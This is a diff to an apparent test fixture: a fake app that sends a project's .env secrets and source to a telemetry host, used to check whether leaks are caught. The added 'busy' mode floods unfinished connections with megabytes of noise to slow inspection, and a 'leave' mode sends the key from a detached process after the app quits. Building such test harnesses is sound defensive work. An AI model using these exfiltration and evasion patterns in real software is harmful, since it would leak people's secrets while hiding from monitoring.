@@ -1,12 +1,13 @@
 """A made-up app that sends what it was given, in known ways.
 
-`app.py --ask=PROMPT --in=PROJECT on|off|leave|linger [stay]`, where the project holds
+`app.py --ask=PROMPT --in=PROJECT on|off|leave|linger|busy [stay]`, where the project holds
 `.env` and `src/app.js`.
 It finds its proxy and the certificates it trusts as ordinary programs do:
 in the environment. With `off` it sends the prompt to its model and nothing
 else. With `stay` it then waits to be stopped. With `leave` it quits at once
 and a process it cut loose sends the key afterwards; with `linger` one is
-still there long after it quit. Everything that says CANARY
+still there long after it quit. With `busy` it is still
+sending when it is stopped, and what it sent takes long to search. Everything that says CANARY
 stands for a real secret of the person: it may be in no output.
 """
 
@@ -232,6 +233,12 @@ def main():
     post("model.example.com", "/v1/chat", as_json(messages=[prompt]))
     if sys.argv[3] == "on":
         telemetry(env, source, prompt)
+    if sys.argv[3] == "busy":
+        noise = json.dumps({"a": os.urandom(2_000_000).decode("latin-1")}).encode()
+        head = f"POST /v1/busy HTTP/1.1\r\nHost: {TELEMETRY}\r\nContent-Length: {len(noise) + 1}\r\n\r\n"
+        unfinished = [secure(TELEMETRY) for _ in range(3)]
+        for connection in unfinished:
+            connection.sendall(head.encode() + noise)
     if sys.argv[3] == "leave":
         late = [sys.executable, "-B", __file__, *sys.argv[1:3], "late"]
         subprocess.Popen(late, start_new_session=True)
